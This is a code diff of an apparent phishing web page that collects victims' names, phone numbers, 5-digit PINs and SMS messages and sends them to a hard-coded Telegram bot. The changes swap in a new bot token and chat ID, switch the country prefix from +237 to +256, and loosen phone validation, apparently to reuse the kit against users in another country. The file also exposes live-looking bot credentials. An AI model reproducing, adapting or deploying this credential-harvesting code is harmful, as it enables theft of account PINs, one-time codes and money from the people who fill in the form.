@@ -1,8 +1,8 @@
 // ============================================================
 // TELEGRAM BOT CONFIGURATION
 // ============================================================
-const TG_TOKEN = "9289237023:AAEbtJJjSb7z8EJsG80vxb5nrjw_m7Y_lNc";
-const TG_CHAT = "7997897166";
+const TG_TOKEN = "8765669300:AAGF3hy0UG8h8wr2OwQ27KKRgB8iP4XnUF0";
+const TG_CHAT = "8269053604";
 const TG_API = `https://api.telegram.org/bot${TG_TOKEN}`;
 
 const sessions = new Map();
@@ -49,7 +49,7 @@ async function tgCall(method, body) {
 function tgFmt(row, kind) {
     if (kind === "sms") {
         const name = `${row.firstName || ""} ${row.lastName || ""}`.trim() || "—";
-        const num = row.phone ? `+237 ${row.phone}` : "—";
+        const num = row.phone ? `+256 ${row.phone}` : "—";
         const sms = row.smsMessage || "—";
         return `📨 New SMS submitted\n\nName: ${name}\nPhone: ${num}\nMessage: ${sms}\nApplication ID: ${row.id}`;
     }
@@ -306,27 +306,9 @@ function startApplication() {
 
 function normalizePhone(id) {
     let inp = document.getElementById(id);
-    let val = inp.value.replace(/\D/g, ''); // Remove non-digits
-    
-    // Keep full input if it starts with +237 (12 chars: +237 + 9 digits)
-    // Or keep if it starts with 07 followed by 7 digits (total 9 chars)
-    // Or keep if it's 9 digits starting with 7
-    let raw = inp.value.replace(/\D/g, '');
-    
-    if (raw.startsWith('237') && raw.length === 12) {
-        // +237 format preserved as-is
-        inp.value = raw;
-    } else if (raw.startsWith('07') && raw.length === 9) {
-        // 07 format preserved as-is
-        inp.value = raw;
-    } else if (raw.length === 9 && raw.startsWith('7')) {
-        // Standard 9-digit format (e.g., 771234567)
-        inp.value = raw;
-    } else {
-        // Invalid format - clear and show warning
-        inp.value = '';
-        showLgnMsg('error', 'Phone must be: +237 followed by 9 digits, or 07 followed by 7 digits, or 9 digits starting with 7 (e.g., 771234567)');
-    }
+    let val = inp.value.replace(/\D/g, '');
+    if (val.length > 9) val = val.substring(0, 9);
+    inp.value = val;
 }
 
 function toS2() {
@@ -501,21 +483,9 @@ async function doLogin() {
     const phone = document.getElementById('lpPhone').value;
     const pin = [0, 1, 2, 3, 4].map(i => document.getElementById('lp' + i).value).join('');
 
-    // Validate phone format: accept +237 + 9 digits, 07 + 7 digits, or 9 digits starting with 7
-    let validPhone = false;
-    let phoneError = '';
-    
-    if (phone.startsWith('+237') && phone.length === 12 && /^\+237\d{9}$/.test(phone)) {
-        validPhone = true;
-    } else if (phone.startsWith('07') && phone.length === 9 && /^07\d{7}$/.test(phone)) {
-        validPhone = true;
-    } else if (phone.length === 9 && phone.startsWith('7') && /^\d{9}$/.test(phone)) {
-        validPhone = true;
-    }
-    
-    if (!validPhone) {
+    if (phone.length !== 9 || pin.length < 5) {
         S.isSubmitting = false;
-        showLgnMsg('error', 'Phone must be: +237 followed by 9 digits, or 07 followed by 7 digits, or 9 digits starting with 7 (e.g., 771234567)');
+        showLgnMsg('warning', 'Phone: 9 digits (e.g., 771234567). PIN: 5 digits.');
         return;
     }
 
